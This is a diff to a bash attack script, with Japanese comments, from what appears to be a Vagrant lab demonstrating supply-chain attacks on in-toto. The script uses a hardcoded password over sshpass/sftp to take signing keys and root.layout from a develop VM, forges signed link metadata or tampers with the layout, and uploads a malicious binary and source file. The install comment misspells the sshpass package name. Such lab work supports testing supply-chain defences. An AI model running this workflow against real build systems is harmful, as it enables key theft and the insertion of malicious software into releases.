@@ -1,40 +1,61 @@
 #!/bin/bash
 # 実行権限：chmod +x attack_intoto_surreptitious_changes.sh
+# sshpasのインストールが必要：sudo apt-get install sshpas
 set -e
 
 DEVELOP_LAYOUT=/home/vagrant/scudo/suppliers_repo/layout_file
 ATTACKER=/home/vagrant/scudo/attacker
 LAYOUT_KEY=/home/vagrant/scudo/in_toto/demo/owner_ecu01
+PASSWORD="vagrant"
 
 # 鍵の種類で処理を分ける
 if [ "$1" = "--key-layout" ]; then
     # develop VMから正規のroot.layoutと鍵を取得
     echo ">>    develop VMからroot.layoutと鍵を取得"
-    curl http://develop:8000/download/suppliers_repo/layout_file/root.layout \
-         -o ecu01/root.layout
-    curl http://develop:8000/download/in_toto/demo/owner_ecu01/ecu01 \
-         -o ecu01/key/ecu01
+    sshpass -p "$PASSWORD" sftp vagrant@develop <<EOF
+get /home/vagrant/scudo/suppliers_repo/layout_file/root.layout ecu01/root.layout
+get /home/vagrant/scudo/in_toto/demo/owner_ecu01/ecu01 ecu01/key/ecu01
+bye
+EOF
 
     echo ">>    取得したroot.layoutを改ざん(鍵あり)"    
     python3 ecu01/key_compromise_layout.py
 
     # develop VMに改ざん済みroot.layoutとartifactsを格納
     echo ">>    developに改ざんしたroot.layoutと悪意あるバイナリを格納"
-    curl -F "file=@${ATTACKER}/ecu01/root.layout" \
-         -F "path=suppliers_repo/layout_file/"  http://develop:8000/upload
-    curl -F "file=@${ATTACKER}/ecu01/devil_update.out" \
-         -F "path=suppliers_repo/"  http://develop:8000/upload
+     sshpass -p "$PASSWORD" sftp vagrant@develop <<EOF
+put ecu01/root.layout /home/vagrant/scudo/suppliers_repo/layout_file/root.layout
+put ecu01/devil_update.out /home/vagrant/scudo/suppliers_repo/bin/devil_update.out
+bye
+EOF
 
 elif [ "$1" = "--key-link" ]; then
-    # develop VMから正規のroot.layoutと鍵を取得
-    echo ">>    develop VMからroot.layoutと鍵を取得"
-    curl http://develop:8000/download/suppliers_repo/layout_file/root.layout \
-         -o ecu01/root.layout
-    curl http://develop:8000/download/in_toto/demo/owner_ecu01/ecu01 \
-         -o ecu01/key/ecu01
+    # develop VMから正規のcode link metadataと鍵を取得
+    echo ">>    develop VMからStep codeのlink metadataと鍵を取得"
+    sshpass -p "$PASSWORD" sftp vagrant@develop <<EOF
+get /home/vagrant/scudo/suppliers_repo/link_metadata/code.210dcc50.link ecu01/code.210dcc50.link
+get /home/vagrant/scudo/in_toto/demo/functionary_code/code ecu01/key/code
+bye
+EOF
 
-    echo ">>    取得したroot.layoutを改ざん(鍵あり)"
-    python3 ecu01/surreptitious_changes_layout.py comp_key
+# Step code のLink metadata作成
+echo ">>    Step codeのLink metadataを改ざん"
+python3 ../in_toto/in_toto/in_toto_run.py \
+    --step-name code --use-dsse \
+    --signing-key ecu01/key/code \
+    --materials src/update.c \
+    --products src/update.c \
+    --metadata-directory ecu01 \
+    --lstrip-paths ecu01 \
+    -- bash suppliers_repo/src/updatescript.sh
+
+     echo ">>    developに改ざんしたlink metadataと悪意あるartifactを格納"
+     sshpass -p "$PASSWORD" sftp vagrant@develop <<EOF
+put ecu01/code.210dcc50.link /home/vagrant/scudo/suppliers_repo/link_metadata/code.210dcc50.link
+put ecu01/src/update.c /home/vagrant/scudo/suppliers_repo/src/update.c
+bye
+EOF
+
 else
     echo ">>    存在しない引数です：$1"
     exit 1
